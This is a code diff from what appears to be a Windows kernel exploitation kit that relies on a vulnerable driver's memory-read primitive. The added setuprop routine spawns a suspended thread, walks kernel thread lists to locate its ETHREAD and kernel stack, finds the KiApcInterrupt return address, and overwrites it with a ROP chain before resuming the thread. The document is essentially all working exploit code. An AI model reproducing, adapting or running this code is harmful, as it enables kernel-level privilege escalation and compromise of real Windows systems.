@@ -1,13 +1,46 @@
-#include "thread.h"
+#include "kit.h"
+#include "Windows.h"
 
-UINT64 tidfinder(VulnerableDriver& driver, DWORD tid, const kerneloffsets& offsets) {//finding ethread, then looking for the tid in this process.
+static DWORD WINAPI randomFunction(LPVOID lpParam) {
+    return 0;
+}
+
+//Conner mg car create dummy thread code
+HANDLE createdummyThread(void)
+{
+    HANDLE dummyThread = CreateThread(
+        NULL,
+        0,
+        (LPTHREAD_START_ROUTINE)randomFunction,
+        NULL,
+        CREATE_SUSPENDED,
+        NULL
+    );
+
+    if (dummyThread == (HANDLE)-1)
+    {
+        goto exit;
+    }
+    else
+    {
+        return dummyThread;
+    }
+exit:
+    return (HANDLE)-1;
+}
+
+
+UINT64 Kit::tidfinder(DWORD tid) {//finding ethread, then looking for the tid in this process.
     DWORD mypid = GetCurrentProcessId();
     UINT64 myprocess = getprocessbypid(driver, mypid, offsets);
 
     UINT64 head = myprocess + offsets.EP_ThreadListHead;  //ep thread list head
+    //printf("offset of ET_ThreadListEntry: %llx, ET_Ccid: %llx\n", offsets.ET_ThreadListEntry, offsets.ET_Cid);
+
 
     UINT64 currentflink;
     driver.Read(&currentflink, head, 0x8);
+
 
     //printf("debugging cause i suck at programming. myprocess head: %llx.\n my head : %llx\n, my flink: %llx", myprocess, head, currentflink);
     while (currentflink != head && currentflink != 0) {
@@ -23,13 +56,12 @@ UINT64 tidfinder(VulnerableDriver& driver, DWORD tid, const kerneloffsets& offse
         if (currentid == (UINT64)tid) {
             return ethread;
         }
-
         driver.Read(&currentflink, currentflink, 0x8); //flink of thread 
     }
     return 0;
 }
 
-UINT64 stackbasefinder(VulnerableDriver& driver, UINT64 ethread, const kerneloffsets& offsets) {
+UINT64 Kit::stackbasefinder(UINT64 ethread) {
     //the ethread strcuture at 0x0 points to kthread struct
     //ktrhead 0x40 offset is stack base. 
     UINT64 stackbase;
@@ -37,7 +69,7 @@ UINT64 stackbasefinder(VulnerableDriver& driver, UINT64 ethread, const kerneloff
     return stackbase;
 }
 
-UINT64 targetretaddress(VulnerableDriver& driver, UINT64 stackbase, UINT64 ntobase, const kerneloffsets& offsets) {
+UINT64 Kit::targetretaddress(UINT64 stackbase, UINT64 ntobase) {
     //this should find the return address of the apcinterrupt call so we can overwrite it on our stack. 
     //this is mostly safe? hasnt recked yet, ive had stack as low as 0x6000
     UINT64 kiBase = ntobase + offsets.KiApcInterruptBase;
@@ -60,4 +92,39 @@ UINT64 targetretaddress(VulnerableDriver& driver, UINT64 stackbase, UINT64 ntoba
         }
     }
     return finalval;
+}
+
+
+void Kit::setuprop() {
+    printf("Entering rop chain creation, spawning dummy thread.\n");
+
+    HANDLE getthreadHandle = createdummyThread();
+    printf("Thread handle: %llx\n", getthreadHandle);
+   
+
+    DWORD tid = GetThreadId(getthreadHandle);
+    if (getthreadHandle == (HANDLE)-1)
+    {
+        printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError());
+        return;
+    }
+    printf("[+] Created the \"dummy thread\"!\n");
+
+    Sleep(50);
+
+    UINT64 tidaddr = tidfinder(tid);
+    printf("tid found: %llx\n", tidaddr);
+
+    UINT64 stackbase = stackbasefinder(tidaddr);
+    printf("stack base of thread: %llx\n", stackbase);
+
+    UINT64 ntobase = offsets.NTOSKRNLbase;
+    printf("nroskrnlbase: %llx\n", ntobase);
+
+    UINT64 targetret = targetretaddress(stackbase, ntobase);
+    printf("target return address to overwrite: %llx\n", targetret);
+
+    ropreturn(ntobase, targetret, (UINT64)getthreadHandle);
+    ResumeThread(getthreadHandle);
+    printf("thread ended and it worked :) \n");
 }
